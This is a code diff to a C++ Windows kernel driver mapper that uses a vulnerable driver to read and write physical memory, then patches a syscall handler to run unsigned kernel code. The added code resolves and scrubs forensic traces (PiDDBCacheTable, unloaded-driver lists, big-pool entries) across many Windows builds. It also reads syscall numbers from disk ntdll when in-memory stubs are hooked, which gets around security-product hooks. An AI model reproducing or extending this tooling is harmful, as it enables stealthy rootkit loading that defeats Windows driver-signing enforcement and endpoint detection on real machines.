@@ -87,14 +87,84 @@ struct pefile {
         }
         return 0;
     }
+
+    // raw section data access for pattern scanning / byte compares
+    struct sec_info { char name[9]; uint32_t vsz, va, rsz, rp, chars; };
+    std::vector<sec_info> section_list() const {
+        std::vector<sec_info> out;
+        for (int i = 0; i < num_sections(); i++) {
+            uint8_t* s = sections() + i * 40;
+            sec_info si{};
+            memcpy(si.name, s, 8);
+            si.vsz = *(uint32_t*)(s + 8);
+            si.va = *(uint32_t*)(s + 12);
+            si.rsz = *(uint32_t*)(s + 16);
+            si.rp = *(uint32_t*)(s + 20);
+            si.chars = *(uint32_t*)(s + 36);
+            if (si.rsz && (uint64_t)si.rp + si.rsz <= size) out.push_back(si);
+        }
+        return out;
+    }
+    bool section_bounds(const char* name, uint32_t* va, uint32_t* vsz, uint32_t* rp, uint32_t* rsz) const {
+        for (int i = 0; i < num_sections(); i++) {
+            uint8_t* s = sections() + i * 40;
+            char nm[9] = {};
+            memcpy(nm, s, 8);
+            if (strncmp(nm, name, 8) != 0) continue;
+            if (va) *va = *(uint32_t*)(s + 12);
+            if (vsz) *vsz = *(uint32_t*)(s + 8);
+            if (rp) *rp = *(uint32_t*)(s + 20);
+            if (rsz) *rsz = *(uint32_t*)(s + 16);
+            return true;
+        }
+        return false;
+    }
+    // read n bytes from the file image at RVA; false if outside any section raw data
+    bool rva_read(uint32_t rva, void* out, uint32_t n) const {
+        for (int i = 0; i < num_sections(); i++) {
+            uint8_t* s = sections() + i * 40;
+            uint32_t va = *(uint32_t*)(s + 12), rsz = *(uint32_t*)(s + 16), rp = *(uint32_t*)(s + 20);
+            if (rsz && rva >= va && (uint64_t)rva + n <= (uint64_t)va + rsz) {
+                uint64_t off = (uint64_t)rp + (rva - va);
+                if (off + n > size) return false;
+                memcpy(out, data + off, n);
+                return true;
+            }
+        }
+        return false;
+    }
 };
+
+static uint32_t syscall_stub_no(const uint8_t* fn) {
+    if (fn && fn[0] == 0x4C && fn[1] == 0x8B && fn[2] == 0xD1 && fn[3] == 0xB8)
+        return *(const uint32_t*)(fn + 4);
+    return 0;
+}
+
+static uint32_t sysno_disk(const char* name) {
+    // fallback for hooked/in-memory ntdll stubs: read the syscall number from disk ntdll.dll
+    char sysdir[MAX_PATH] = {}, path[MAX_PATH * 2] = {};
+    GetSystemDirectoryA(sysdir, MAX_PATH);
+    _snprintf_s(path, sizeof(path), _TRUNCATE, "%s\\ntdll.dll", sysdir);
+    pefile pe;
+    if (!pe.load(path)) return 0;
+    uint32_t rva = pe.export_rva_by_name(name);
+    if (!rva) return 0;
+    uint8_t code[16] = {};
+    if (!pe.rva_read(rva, code, sizeof(code))) return 0;
+    return syscall_stub_no(code);
+}
 
 static uint32_t sysno(const char* name) {
     uint8_t* fn = (uint8_t*)GetProcAddress(GetModuleHandleW(L"ntdll.dll"), name);
-    if (fn && fn[0] == 0x4C && fn[1] == 0x8B && fn[2] == 0xD1 && fn[3] == 0xB8)
-        return *(uint32_t*)(fn + 4);
-    return 0;
+    uint32_t n = syscall_stub_no(fn);
+    if (n) return n;
+    return sysno_disk(name);
 }
+
+static const uint64_t KVA_MIN = 0xFFFF800000000000ULL;
+static const uint64_t KVA_MAX = 0xFFFFFFFFFFFF0000ULL;
+static bool is_kva(uint64_t p) { return p >= KVA_MIN && p < KVA_MAX; }
 
 static uint64_t nt_phys_base(pm::physmem& pm, uint64_t ram_max) {
     char sysdir[MAX_PATH], ntpath[MAX_PATH];
@@ -107,14 +177,22 @@ static uint64_t nt_phys_base(pm::physmem& pm, uint64_t ram_max) {
     bool ok = ReadFile(f, fh, sizeof(fh), &rd, nullptr) && rd == sizeof(fh);
     CloseHandle(f);
     if (!ok) return 0;
-    uint32_t disk_ts = *(uint32_t*)(fh + *(uint32_t*)(fh + 0x3C) + 8);
-    for (uint64_t pa = 0x200000; pa + 0x200000 < ram_max; pa += 0x200000) {
-        if (pm.read<uint16_t>(pa) != 0x5A4D) continue;
-        uint32_t lf = pm.read<uint32_t>(pa + 0x3C);
-        if (lf > 0x200 || pm.read<uint32_t>(pa + lf) != 0x00004550) continue;
-        if (pm.read<uint32_t>(pa + lf + 8) == disk_ts) return pa;
-    }
-    return 0;
+    uint32_t lf0 = *(uint32_t*)(fh + 0x3C);
+    if (lf0 > sizeof(fh) - 0x20) return 0;
+    uint32_t disk_ts = *(uint32_t*)(fh + lf0 + 8);
+    auto scan = [&](uint64_t step, uint64_t start) -> uint64_t {
+        if (ram_max <= start) return 0;
+        for (uint64_t pa = start; pa + 0x1000 < ram_max; pa += step) {
+            if (pm.read<uint16_t>(pa) != 0x5A4D) continue;
+            uint32_t lf = pm.read<uint32_t>(pa + 0x3C);
+            if (lf > 0x200 || pm.read<uint32_t>(pa + lf) != 0x00004550) continue;
+            if (pm.read<uint32_t>(pa + lf + 8) == disk_ts) return pa;
+        }
+        return 0;
+    };
+    uint64_t pa = scan(0x200000, 0x200000);
+    if (!pa) pa = scan(0x100000, 0x100000);
+    return pa;
 }
 
 // creates the svc key manually so we dont need sc.exe
@@ -863,6 +941,20 @@ static bool parse_driver(std::vector<uint8_t>& raw, pe_image& pd, std::string& e
         if (s.Misc.VirtualSize && (uint64_t)s.VirtualAddress + s.Misc.VirtualSize > img_sz) return fail("section virtual range out of image");
         if (s.SizeOfRawData && (uint64_t)s.VirtualAddress + s.SizeOfRawData > img_sz) return fail("section raw range out of image");
     }
+    {
+        uint32_t entry = nt->OptionalHeader.AddressOfEntryPoint;
+        bool entry_exec = false;
+        for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+            const auto& s = secs[i];
+            uint32_t span = std::max(s.Misc.VirtualSize, s.SizeOfRawData);
+            if ((s.Characteristics & IMAGE_SCN_MEM_EXECUTE) &&
+                entry >= s.VirtualAddress && entry < s.VirtualAddress + span) {
+                entry_exec = true;
+                break;
+            }
+        }
+        if (!entry_exec) return fail("AddressOfEntryPoint not inside an executable section");
+    }
     pd.dos = dos; pd.nt = nt; pd.secs = secs;
     pd.image_size = img_sz; pd.headers_size = hdr_sz; pd.entry_rva = nt->OptionalHeader.AddressOfEntryPoint;
     return true;
@@ -906,13 +998,15 @@ static void show_imports(const std::vector<uint8_t>& img, const pe_image& pd) {
         if(!desc->Name && !desc->FirstThunk) break;
         if (!desc->Name || desc->Name >= pd.image_size) { WARN("malformed import descriptor %zu", d); break; }
         const char* mod = reinterpret_cast<const char*>(img.data() + desc->Name);
+        char modbuf[33] = {};
+        for (size_t k = 0; k < 32 && (size_t)desc->Name + k < pd.image_size && mod[k]; k++) modbuf[k] = mod[k];
         uint32_t lookup_rva = desc->OriginalFirstThunk ? desc->OriginalFirstThunk : desc->FirstThunk;
         uint32_t n = 0;
         if (lookup_rva && (uint64_t)lookup_rva + 8 <= pd.image_size) {
             const auto* th = reinterpret_cast<const IMAGE_THUNK_DATA64*>(img.data() + lookup_rva);
             while (n < 4096 && (uint64_t)lookup_rva + (uint64_t)(n + 1) * 8 <= pd.image_size && th[n].u1.AddressOfData) n++;
         }
-        LOG("imports: %-24s %u functions%s", mod, n,
+        LOG("imports: %-24s %u functions%s", modbuf, n,
             (desc->OriginalFirstThunk ? "" : " (no OFT)"));
     }
 }
@@ -997,6 +1091,9 @@ static const wchar_t* DROP_FILE = L"C:\\Windows\\Temp\\pwrmon.sys";
 // per-nt-build globals. all are checked by timestamp before any of them get
 // touched - wrong piddb lock RVA = ExAcquireResourceExclusiveLite on random data
 // = bugcheck 0x18. add new builds here, everything else maps without scrubbing.
+// verified nt builds (add more rows from PDB symbols whenever a new update ships;
+// every row is checked by nt TimeDateStamp before use). anything not in the
+// table falls back to the pattern scanners below.
 struct nt_build {
     uint32_t ts;
     const char* ver;
@@ -1005,18 +1102,318 @@ struct nt_build {
     uint64_t unloaded;
     uint64_t poolbig_table;
     uint64_t poolbig_size;
+    uint64_t poolbig_stride; // 0x18 on win10, 0x20 on win11 (ProcessBilled field)
+    uint64_t ksdt;           // KeServiceDescriptorTable RVA
 };
 
 static const nt_build kBuilds[] = {
-    { 0x1C62BEE3u, "19041.6456", 0xC44B40, 0xD2F000, 0xC2A440, 0xC16B70, 0xC16B88 },
-    { 0xEAEB45C9u, "19041.3324", 0xC44A80, 0xD2F000, 0xC2A7F8, 0xC169E8, 0xC169E0 },
+    { 0x1C62BEE3u, "19041.6456", 0xC44B40, 0xD2F000, 0xC2A440, 0xC16B70, 0xC16B88, 0x18, 0xE018C0ULL },
+    { 0xEAEB45C9u, "19041.3324", 0xC44A80, 0xD2F000, 0xC2A7F8, 0xC169E8, 0xC169E0, 0x18, 0xE018C0ULL },
+    { 0x39584DE7u, "19041.7940", 0xC44B60, 0xD2F000, 0xC2A8A8, 0xC19330, 0xC19348, 0x18, 0xE018C0ULL },
+    { 0x58BAD9EEu, "22000.3260", 0xC45F40, 0xD3D330, 0xC29CA8, 0xC157B8, 0xC157C0, 0x20, 0xE018C0ULL },
+    { 0x45D9E6CEu, "22621.7714", 0xC5CA20, 0xD55320, 0xC13618, 0xC2D790, 0xC2D7A8, 0x20, 0xE018C0ULL },
+    { 0x30118B44u, "26100.10248", 0xF8C800, 0xFDB490, 0xEF57D0, 0xEFB088, 0xEFB068, 0x20, 0x12018C0ULL },
+    { 0xF9310087u, "28000.3779", 0xF85480, 0xFD94C0, 0xEFA0E8, 0xF03908, 0xF038F0, 0x20, 0x12018C0ULL },
+    { 0xE78894BCu, "17763.9623", 0x435CA0, 0x96FEB0, 0x41BB18, 0x408238, 0x40AA68, 0x18, 0x55A880ULL },
 };
-static const uint64_t RVA_KSDT = 0xE018C0ULL;
 
 static const nt_build* find_build(uint32_t ts) {
     for (const auto& b : kBuilds)
         if (b.ts == ts) return &b;
     return nullptr;
+}
+
+// ---------------------------------------------------------------------------
+// dynamic nt symbol/global resolution for builds not in kBuilds
+// ---------------------------------------------------------------------------
+
+struct nt_resolved {
+    bool have_piddb = false;
+    uint64_t piddb_lock_rva = 0, piddb_table_rva = 0;
+    bool have_unloaded = false;
+    uint64_t unloaded_rva = 0;
+    bool have_poolbig = false;
+    uint64_t poolbig_table_rva = 0, poolbig_size_rva = 0, poolbig_stride = 0x18;
+    std::vector<uint32_t> ksdt_rvas;
+    std::vector<std::pair<uint32_t, uint32_t>> poolbig_pairs;
+};
+
+// pat entries: 0..255 exact byte, -1 wildcard
+static std::vector<uint32_t> pattern_hits(const pefile& pe, const std::vector<int>& pat, size_t max_hits) {
+    std::vector<uint32_t> hits;
+    std::vector<pefile::sec_info> secs = pe.section_list();
+    const size_t n = pat.size();
+    for (const auto& s : secs) {
+        if (!(s.chars & 0x20000000)) continue;
+        const uint8_t* d = pe.data + s.rp;
+        for (size_t i = 0; i + n <= s.rsz; i++) {
+            bool ok = true;
+            for (size_t j = 0; j < n; j++) {
+                if (pat[j] >= 0 && d[i + j] != (uint8_t)pat[j]) { ok = false; break; }
+            }
+            if (ok) {
+                hits.push_back(s.va + (uint32_t)i);
+                if (hits.size() >= max_hits) return hits;
+            }
+        }
+    }
+    return hits;
+}
+
+static bool resolve_lea_rip(const pefile& pe, uint32_t instr_rva, uint32_t* target_out) {
+    uint8_t b[7] = {};
+    if (!pe.rva_read(instr_rva, b, sizeof(b))) return false;
+    if (b[0] != 0x48 || b[1] != 0x8D) return false; // caller picked modrm 0x0D etc; only check rex/opcode
+    int32_t disp = *(int32_t*)(b + 3);
+    int64_t t = (int64_t)instr_rva + 7 + disp;
+    if (t < 0 || t > 0xFFFFFFFFLL) return false;
+    *target_out = (uint32_t)t;
+    return true;
+}
+
+// true if [rva, rva+n) lies inside a non-executable image section (globals live
+// in .data, ALMOSTRO, PAGEDATA, ... depending on the build)
+static bool rva_in_nonexec_section(const pefile& pe, uint32_t rva, uint32_t n) {
+    for (int i = 0; i < pe.num_sections(); i++) {
+        uint8_t* s = pe.sections() + i * 40;
+        uint32_t vsz = *(uint32_t*)(s + 8), va = *(uint32_t*)(s + 12);
+        uint32_t rsz = *(uint32_t*)(s + 16), ch = *(uint32_t*)(s + 36);
+        uint32_t span = std::max(vsz, rsz);
+        if (rva >= va && (uint64_t)rva + n <= (uint64_t)va + span)
+            return !(ch & 0x20000000);
+    }
+    return false;
+}
+
+// try to find PiDDBLock near a PiDDBCacheTable reference match: the lock is
+// referenced by a repeated `lea rcx,[rip+x]` (x non-exec, x != table) in the
+// same pageable function shortly before the table reference.
+static bool find_lock_near(const pefile& pe, const std::vector<pefile::sec_info>& secs,
+                           uint32_t m0, uint32_t table, uint32_t* lock_out) {
+    const uint32_t W = 0x1000;
+    for (const auto& s : secs) {
+        if (!(s.chars & 0x20000000)) continue;
+        if (m0 < s.va || m0 >= s.va + s.rsz) continue;
+        const uint8_t* d = pe.data + s.rp;
+        uint32_t lo = (m0 - s.va > W) ? (m0 - W) : s.va;
+        uint32_t hi = m0;
+        struct cand { uint32_t tgt; int count; uint32_t lastpos; };
+        std::vector<cand> cands;
+        for (uint32_t r = lo; r + 7 <= hi; r++) {
+            size_t o = (size_t)(r - s.va);
+            if (d[o] != 0x48 || d[o + 1] != 0x8D || d[o + 2] != 0x0D) continue;
+            int32_t disp = *(const int32_t*)(d + o + 3);
+            int64_t t = (int64_t)r + 7 + disp;
+            if (t < 0 || t > 0xFFFFFFFFLL) continue;
+            uint32_t tgt = (uint32_t)t;
+            if (tgt == table || !rva_in_nonexec_section(pe, tgt, 0x68)) continue;
+            bool found = false;
+            for (auto& c : cands) if (c.tgt == tgt) { c.count++; c.lastpos = r; found = true; break; }
+            if (!found) cands.push_back({ tgt, 1, r });
+        }
+        int best_count = 0;
+        uint32_t best_pos = 0, best_lock = 0;
+        for (auto& c : cands) {
+            if (c.count >= 2 && (best_count == 0 || c.lastpos > best_pos)) {
+                best_count = c.count; best_pos = c.lastpos; best_lock = c.tgt;
+            }
+        }
+        if (best_count >= 2) { *lock_out = best_lock; return true; }
+        return false;
+    }
+    return false;
+}
+
+// PiDDBCacheTable via lea pattern; PiDDBLock via the repeated `lea rcx,[lock]`
+// pair right before the table reference in the same pageable function
+// (validated against 17763/19041/22000/22621/26100/28000 nt builds).
+static bool scan_piddb(const pefile& pe,
+                       uint32_t* table_out, uint32_t* lock_out, std::string& how) {
+    std::vector<pefile::sec_info> secs = pe.section_list();
+    struct tmatch { uint32_t match, lea_rva, table; };
+    std::vector<tmatch> tms;
+    const std::vector<int> t1 = {0x66, 0x03, 0xD2, 0x48, 0x8D, 0x0D, -1, -1, -1, -1};
+    const std::vector<int> t2 = {0x48, 0x8B, 0xF9, 0x33, 0xC0, 0x48, 0x8D, 0x0D, -1, -1, -1, -1};
+    for (uint32_t m : pattern_hits(pe, t1, 8)) tms.push_back({ m, m + 3, 0 });
+    for (uint32_t m : pattern_hits(pe, t2, 8)) tms.push_back({ m, m + 5, 0 });
+    struct tcand { uint32_t table; int votes; };
+    std::vector<tcand> votes;
+    for (auto& tm : tms) {
+        uint32_t tgt = 0;
+        if (!resolve_lea_rip(pe, tm.lea_rva, &tgt)) continue;
+        if (!rva_in_nonexec_section(pe, tgt, 0x68)) continue;
+        tm.table = tgt;
+        bool found = false;
+        for (auto& v : votes) if (v.table == tgt) { v.votes++; found = true; break; }
+        if (!found) votes.push_back({ tgt, 1 });
+    }
+    // pattern hits can have false positives that resolve to unrelated globals
+    // (e.g. 28000 has a second t2 site in .text). a candidate only counts when a
+    // valid PiDDBLock reference sits right before its match.
+    for (auto& v : votes) {
+        for (auto& tm : tms) {
+            if (tm.table != v.table) continue;
+            uint32_t lock = 0;
+            if (find_lock_near(pe, secs, tm.match, v.table, &lock)) {
+                *table_out = v.table;
+                *lock_out = lock;
+                how = "patterns + proximity";
+                return true;
+            }
+        }
+    }
+    if (votes.empty()) return false;
+
+    // fallback: kdmapper-style PiDDBLock patterns (cover 22000/22621 and some updates)
+    const std::vector<int> p1 = {
+        0x8B,0xD8,0x85,0xC0,0x0F,0x88,-1,-1,-1,-1,0x65,0x48,0x8B,0x04,0x25,-1,-1,-1,-1,
+        0x66,0xFF,0x88,-1,-1,-1,-1,0xB2,0x01,0x48,0x8D,0x0D,-1,-1,-1,-1,
+        0xE8,-1,-1,-1,-1,0x4C,0x8B,0x00,0x24 };
+    const std::vector<int> p2 = {
+        0x48,0x8B,0x0D,-1,-1,-1,-1,0x48,0x85,0xC9,0x0F,0x85,-1,-1,-1,-1,
+        0x48,0x8D,0x0D,-1,-1,-1,-1,0xE8,-1,-1,-1,-1,0xE8 };
+    const std::vector<int> p3 = {
+        0x8B,0xD8,0x85,0xC0,0x0F,0x88,-1,-1,-1,-1,0x65,0x48,0x8B,0x04,0x25,-1,-1,-1,-1,
+        0x48,0x8D,0x0D,-1,-1,-1,-1,0xB2,0x01,0x66,0xFF,0x88,-1,-1,-1,-1,0x90,
+        0xE8,-1,-1,-1,-1,0x4C,0x8B,0x00,0x24 };
+    struct lp { const std::vector<int>* pat; uint32_t lea_off; };
+    std::vector<lp> lps = { { &p1, 28 }, { &p2, 16 }, { &p3, 19 } };
+    for (auto& x : lps) {
+        for (uint32_t m : pattern_hits(pe, *x.pat, 4)) {
+            uint32_t tgt = 0;
+            if (!resolve_lea_rip(pe, m + x.lea_off, &tgt)) continue;
+            if (!rva_in_nonexec_section(pe, tgt, 0x68)) continue;
+            *table_out = votes[0].table;
+            *lock_out = tgt;
+            how = "kdmapper patterns";
+            return true;
+        }
+    }
+    return false;
+}
+
+// PoolBigPageTable / PoolBigPageTableSize: code doing the big-pool hash lookup
+// has `imul reg, reg, 0x9e5f` right after loading both globals via RIP-relative
+// movs. collect every non-exec target referenced within 0x90 bytes before each
+// imul site as candidate pairs; runtime values pick the real pair.
+static void scan_poolbig_pairs(const pefile& pe,
+                               std::vector<std::pair<uint32_t, uint32_t>>& pairs) {
+    std::vector<pefile::sec_info> secs = pe.section_list();
+    auto add_pair = [&](uint32_t a, uint32_t b) {
+        if (a == b) return;
+        if (pairs.size() >= 32) return;
+        if (a > b) std::swap(a, b);
+        for (const auto& p : pairs) if (p.first == a && p.second == b) return;
+        pairs.push_back({ a, b });
+    };
+    for (const auto& s : secs) {
+        if (!(s.chars & 0x20000000)) continue;
+        const uint8_t* d = pe.data + s.rp;
+        for (size_t k = 4; k + 4 <= s.rsz; k++) {
+            if (d[k] != 0x5F || d[k + 1] != 0x9E || d[k + 2] != 0x00 || d[k + 3] != 0x00) continue;
+            bool is_rex = (d[k - 3] == 0x48 || d[k - 3] == 0x49 || d[k - 3] == 0x4C || d[k - 3] == 0x4D);
+            bool enc = (is_rex && d[k - 2] == 0x69) || (d[k - 2] == 0x69);
+            if (!enc) continue;
+            uint32_t refs[8];
+            int nrefs = 0;
+            size_t lo = (k > 0x90) ? (k - 0x90) : 0;
+            size_t hi = k;
+            for (size_t j = lo; j + 7 <= hi; j++) {
+                if (!(d[j] == 0x48 || d[j] == 0x4C)) continue;
+                if (d[j + 1] != 0x8B || (d[j + 2] & 0xC7) != 0x05) continue;
+                int32_t disp = *(const int32_t*)(d + j + 3);
+                int64_t t = (int64_t)s.va + (int64_t)j + 7 + disp;
+                if (t < 0 || t > 0xFFFFFFFFLL) continue;
+                uint32_t tgt = (uint32_t)t;
+                if (!rva_in_nonexec_section(pe, tgt, 8)) continue;
+                bool dup = false;
+                for (int q = 0; q < nrefs; q++) if (refs[q] == tgt) { dup = true; break; }
+                if (!dup && nrefs < 8) refs[nrefs++] = tgt;
+            }
+            for (int a = 0; a < nrefs; a++)
+                for (int b = a + 1; b < nrefs; b++)
+                    add_pair(refs[a], refs[b]);
+        }
+    }
+}
+
+static void resolve_nt_static(const pefile& ntpe, const nt_build* nb, uint32_t os_build, nt_resolved& r) {
+    static const uint32_t kKsdtGeneric[] = { 0xE018C0, 0x12018C0, 0x55A880 };
+    auto add_ksdt = [&](uint32_t v) {
+        if (!v) return;
+        for (uint32_t x : r.ksdt_rvas) if (x == v) return;
+        r.ksdt_rvas.push_back(v);
+    };
+    if (nb) {
+        r.have_piddb = nb->piddb_lock && nb->piddb_table;
+        r.piddb_lock_rva = nb->piddb_lock;
+        r.piddb_table_rva = nb->piddb_table;
+        r.have_unloaded = nb->unloaded != 0;
+        r.unloaded_rva = nb->unloaded;
+        r.have_poolbig = nb->poolbig_table && nb->poolbig_size;
+        r.poolbig_table_rva = nb->poolbig_table;
+        r.poolbig_size_rva = nb->poolbig_size;
+        r.poolbig_stride = nb->poolbig_stride ? nb->poolbig_stride : 0x18;
+        add_ksdt((uint32_t)nb->ksdt);
+        for (uint32_t x : kKsdtGeneric) add_ksdt(x);
+        return;
+    }
+    std::string how;
+    uint32_t table = 0, lock = 0;
+    if (scan_piddb(ntpe, &table, &lock, how)) {
+        r.have_piddb = true;
+        r.piddb_table_rva = table;
+        r.piddb_lock_rva = lock;
+        LOG("dynamic PiDDB resolve (%s): lock rva=0x%llx table rva=0x%llx",
+            how.c_str(), (unsigned long long)lock, (unsigned long long)table);
+    } else {
+        WARN("dynamic PiDDBCacheTable/PiDDBLock resolution failed");
+    }
+    scan_poolbig_pairs(ntpe, r.poolbig_pairs);
+    LOG("dynamic PoolBigPage candidates: %zu pair(s)", r.poolbig_pairs.size());
+    r.poolbig_stride = os_build >= 22000 ? 0x20 : 0x18;
+    for (uint32_t x : kKsdtGeneric) add_ksdt(x);
+}
+
+// verify resolved PiDDB globals against live memory before letting the blob lock/delete
+static bool validate_piddb_runtime(pm::physmem& pm, uint64_t ntb, uint64_t ntphys,
+                                   uint64_t nt_size, uint64_t lock_rva, uint64_t table_rva) {
+    if (table_rva + 0x68 > nt_size || lock_rva + 0x80 > nt_size) return false;
+    uint8_t tb[0x68] = {};
+    if (!pm.read(ntphys + table_rva, tb, sizeof(tb))) return false;
+    uint32_t ng = *(uint32_t*)(tb + 0x2C), depth = *(uint32_t*)(tb + 0x30);
+    uint64_t cmp = *(uint64_t*)(tb + 0x48), alloc = *(uint64_t*)(tb + 0x50), fre = *(uint64_t*)(tb + 0x58);
+    auto in_nt = [&](uint64_t p) { return p >= ntb && p < ntb + nt_size; };
+    if (ng == 0 || ng > 0x10000 || depth > 0x40 || !in_nt(cmp) || !in_nt(alloc) || !in_nt(fre)) return false;
+    uint64_t lk = 0;
+    if (!pm.read(ntphys + lock_rva, &lk, 8)) return false;
+    if (!is_kva(lk)) return false;
+    return true;
+}
+
+// pick live PoolBigPageTable/Size candidates by reading their runtime values
+static std::vector<std::pair<uint64_t, uint64_t>> select_poolbig_runtime(
+    pm::physmem& pm, uint64_t ntb, uint64_t ntphys, uint64_t nt_size,
+    const std::vector<std::pair<uint32_t, uint32_t>>& pairs) {
+    std::vector<std::pair<uint64_t, uint64_t>> out;
+    auto is_sz = [](uint64_t v) { return v >= 16 && v <= 0x4000000ULL && (v & (v - 1)) == 0; };
+    for (const auto& pr : pairs) {
+        uint32_t ra = pr.first, rb = pr.second;
+        if ((uint64_t)ra + 8 > nt_size || (uint64_t)rb + 8 > nt_size) continue;
+        uint64_t va = 0, vb = 0;
+        if (!pm.read(ntphys + ra, &va, 8)) continue;
+        if (!pm.read(ntphys + rb, &vb, 8)) continue;
+        uint32_t tr = 0, sr = 0;
+        if (is_kva(va) && !(va >= ntb && va < ntb + nt_size) && is_sz(vb)) { tr = ra; sr = rb; }
+        else if (is_kva(vb) && !(vb >= ntb && vb < ntb + nt_size) && is_sz(va)) { tr = rb; sr = ra; }
+        else continue;
+        bool dup = false;
+        for (const auto& e : out) if (e.first == ntb + tr) dup = true;
+        if (dup) continue;
+        out.push_back({ ntb + tr, ntb + sr });
+        if (out.size() >= 8) break;
+    }
+    return out;
 }
 
 static bool start_byovd(pm::physmem& pm) {
@@ -1162,7 +1559,8 @@ static uint64_t get_nt_base() {
 }
 
 static bool get_handler(pm::physmem& pm, pefile& ntpe, uint64_t ntb, uint64_t ntphys,
-                        uint32_t scno, uint32_t* out_rva, uint64_t* out_pa) {
+                        uint32_t scno, const std::vector<uint32_t>& ksdt_rvas,
+                        uint32_t* out_rva, uint64_t* out_pa) {
     const uint32_t img_sz = ntpe.size_of_image();
     auto exec_rva = [&](uint32_t rva, uint32_t* va_out, uint32_t* span_out) -> bool {
         for (int i = 0; i < ntpe.num_sections(); i++) {
@@ -1218,32 +1616,47 @@ static bool get_handler(pm::physmem& pm, pefile& ntpe, uint64_t ntb, uint64_t nt
         }
         return false;
     };
+    auto try_ksdt_rva = [&](uint32_t rva, const char* src) -> bool {
+        if ((uint64_t)rva + 8 > img_sz) return false;
+        uint64_t table_va = 0;
+        if (!pm.read(ntphys + rva, &table_va, 8)) return false;
+        if (table_va && try_table(table_va, out_rva, out_pa)) {
+            LOG("resolved KSDT via %s at rva 0x%x (service table 0x%llx)", src, rva, (unsigned long long)table_va);
+            return true;
+        }
+        if (try_table(ntb + rva, out_rva, out_pa)) {
+            LOG("resolved service table directly at rva 0x%x (%s)", rva, src);
+            return true;
+        }
+        return false;
+    };
 
-    uint64_t table_va = 0;
-    if (pm.read(ntphys + RVA_KSDT, &table_va, 8)) {
-        DBG("KSDT[0] (from rva 0x%llx) = 0x%llx", (unsigned long long)RVA_KSDT, (unsigned long long)table_va);
-        if (try_table(table_va, out_rva, out_pa)) return true;
-    }
-    // constant stale or different section layout, find a lea r10,[KSDT] site
-    WARN("KSDT constant did not validate, scanning lea r10 candidates...");
-    const uint8_t* d = ntpe.data;
-    for (uint32_t i = 0; i + 7 < ntpe.size; i++) {
-        if (d[i] != 0x4C || d[i + 1] != 0x8D || d[i + 2] != 0x15) continue;
-        int32_t rel = *(const int32_t*)(d + i + 3);
-        uint32_t cand_rva = ntpe.off_to_rva(i) + 7 + (uint32_t)rel;
-        if (cand_rva + 8 > img_sz) continue;
-        uint64_t cand_table = 0;
-        if (!pm.read(ntphys + cand_rva, &cand_table, 8)) continue;
-        if (try_table(cand_table, out_rva, out_pa)) {
-            LOG("resolved KSDT via pattern scan at rva 0x%x (service table 0x%llx)",
-                cand_rva, (unsigned long long)cand_table);
-            return true;
+    for (uint32_t rva : ksdt_rvas)
+        if (try_ksdt_rva(rva, "known KSDT candidate")) return true;
+
+    // fallback: scan executable sections of disk nt for `lea r10, [rip+rel]`
+    // (KiSystemServiceStart and friends; target is KeServiceDescriptorTable on
+    // every nt build tested: 17763/19041/22000/22621/26100/28000)
+    WARN("known KSDT candidates did not validate, scanning lea r10 candidates...");
+    std::vector<pefile::sec_info> secs = ntpe.section_list();
+    size_t tried = 0;
+    for (const auto& s : secs) {
+        if (!(s.chars & 0x20000000)) continue;
+        const uint8_t* d = ntpe.data + s.rp;
+        for (size_t i = 0; i + 7 <= s.rsz; i++) {
+            if (d[i] != 0x4C || d[i + 1] != 0x8D || d[i + 2] != 0x15) continue;
+            int32_t rel = *(const int32_t*)(d + i + 3);
+            int64_t cr = (int64_t)s.va + (int64_t)i + 7 + rel;
+            if (cr <= 0 || cr + 8 > img_sz) continue;
+            uint32_t cand_rva = (uint32_t)cr;
+            bool dup = false;
+            for (uint32_t x : ksdt_rvas) if (x == cand_rva) dup = true;
+            if (dup) continue;
+            tried++;
+            if (try_ksdt_rva(cand_rva, "lea r10 scan")) return true;
         }
-        if (try_table(ntb + cand_rva, out_rva, out_pa)) {
-            LOG("resolved service table directly at rva 0x%x", cand_rva);
-            return true;
-        }
     }
+    WARN("lea r10 scan tried %zu candidates, none validated", tried);
     return false;
 }
 
@@ -1259,10 +1672,9 @@ static bool get_cave(pefile& ntpe, uint32_t need, uint32_t* out_rva, uint32_t* o
         uint32_t end = va + ((vsz + 0xFFF) & ~0xFFFU);
         if (end <= start) return false;
         uint32_t pick = start + (use_extra ? 0x1000u : 0x100u);
-        if (pick < start) return false;
-        if (end - pick < need) {
+        if (pick < start || pick >= end || end - pick < need) {
             pick = start + 0x100u;
-            if (end - pick < need) return false;
+            if (pick < start || pick >= end || end - pick < need) return false;
         }
         *out_rva = pick;
         *out_size = end - pick;
@@ -1289,6 +1701,34 @@ static bool get_cave(pefile& ntpe, uint32_t need, uint32_t* out_rva, uint32_t* o
         }
     }
     return false;
+}
+
+// restore the patched prologue: write, read back, retry. returns true only when
+// the original bytes are confirmed back in place.
+static bool restore_handler_bytes(pm::physmem& pm, uint64_t handler_pa,
+                                  const uint8_t* orig, size_t n, int attempts) {
+    for (int i = 0; i < attempts; i++) {
+        if (pm.write(handler_pa, orig, n)) {
+            uint8_t rb[8] = {};
+            if (n <= sizeof(rb) && pm.read(handler_pa, rb, n) && memcmp(rb, orig, n) == 0)
+                return true;
+        }
+        Sleep(40);
+    }
+    return false;
+}
+
+static void log_nt_resolution(const nt_resolved& r) {
+    LOG("nt resolve: piddb=%d (lock=0x%llx table=0x%llx) unloaded=%d (rva=0x%llx) poolbig=%d (table=0x%llx size=0x%llx stride=0x%llx) ksdt_cands=%zu",
+        (int)r.have_piddb, (unsigned long long)r.piddb_lock_rva, (unsigned long long)r.piddb_table_rva,
+        (int)r.have_unloaded, (unsigned long long)r.unloaded_rva,
+        (int)r.have_poolbig, (unsigned long long)r.poolbig_table_rva, (unsigned long long)r.poolbig_size_rva,
+        (unsigned long long)r.poolbig_stride, r.ksdt_rvas.size());
+    for (size_t i = 0; i < r.ksdt_rvas.size() && i < 8; i++)
+        DBG("  ksdt candidate[%zu] = rva 0x%x", i, r.ksdt_rvas[i]);
+    for (size_t i = 0; i < r.poolbig_pairs.size() && i < 8; i++)
+        DBG("  poolbig candidate pair[%zu] = rva 0x%x / 0x%x", i,
+            r.poolbig_pairs[i].first, r.poolbig_pairs[i].second);
 }
 
 // entry
@@ -1340,6 +1780,7 @@ int wmain(int argc, wchar_t** argv) {
     enable_priv(L"SeBackupPrivilege");
     enable_priv(L"SeRestorePrivilege");
 
+    uint32_t os_build = 0;
     {
         HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
